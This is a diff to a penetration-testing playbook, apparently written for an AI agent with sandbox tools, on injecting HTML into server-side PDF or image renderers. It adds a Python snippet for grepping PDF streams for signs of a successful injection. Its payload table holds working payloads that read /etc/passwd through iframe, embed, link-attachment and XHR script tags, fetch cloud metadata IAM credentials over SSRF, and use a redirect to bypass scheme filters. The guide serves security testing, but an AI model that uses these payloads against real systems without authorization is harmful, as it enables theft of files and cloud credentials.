@@ -19,8 +19,21 @@ is not cosmetic: it is SSRF, file read and sometimes code execution.
 ## Detection — probe and signal
 
 Inject into each field that appears in the rendered output, generate the
-document, and **open the result** (download it; `view_image` or text extraction
-with `pdftotext` in the sandbox).
+document, and **open the result** (PNG/JPEG output: `view_image`). There is no `pdftotext` in the sandbox:
+open the PDF URL in the browser tool and screenshot it, or pull the text and
+any embedded attachment out of the streams in Python:
+
+```python
+import re, sys, zlib
+raw = open(sys.argv[1], "rb").read()
+for m in re.finditer(rb"stream\r?\n(.*?)\r?\nendstream", raw, re.S):
+    try: data = zlib.decompress(m.group(1))
+    except zlib.error: data = m.group(1)
+    if re.search(rb"bz1|root:|BAZ|JS:", data): print(data[:2000])
+```
+
+(Text in a PDF is often split into `(b) Tj (z1) Tj` runs: search for short
+markers, or render in the browser when the grep finds nothing.)
 
 | Step | Payload | Signal |
 |---|---|---|
@@ -30,7 +43,7 @@ with `pdftotext` in the sandbox).
 | 4. Local files | `<iframe src="file:///etc/passwd" width=800 height=800>`, `<embed src=...>`, `<object data=...>`, `<link rel=attachment href="file:///etc/passwd">` (WeasyPrint attaches it to the PDF) | file content in the document or as a PDF attachment |
 | 4b. JS file read | `<script>x=new XMLHttpRequest();x.onload=function(){document.write(this.responseText)};x.open("GET","file:///etc/passwd");x.send();</script>` | content written |
 | 5. Internal SSRF | `<iframe src="http://169.254.169.254/latest/meta-data/iam/security-credentials/">`, `http://localhost:port/`, internal hostnames | metadata/internal page rendered → see `ssrf`, `cloud/aws` |
-| 6. Redirect trick | point `<img>`/`<iframe>` at your server which 302s to `file://` or `http://169.254.169.254/` | bypasses scheme filters on the input |
+| 6. Redirect trick | point `<img>`/`<iframe>` at a server that 302s to `file://` or `http://169.254.169.254/` | bypasses scheme filters on the input. Needs a public server you control (interactsh cannot redirect, and the sandbox is not reachable from the internet): if you have none, report steps 2–5 and name this escalation |
 
 Engine notes:
 
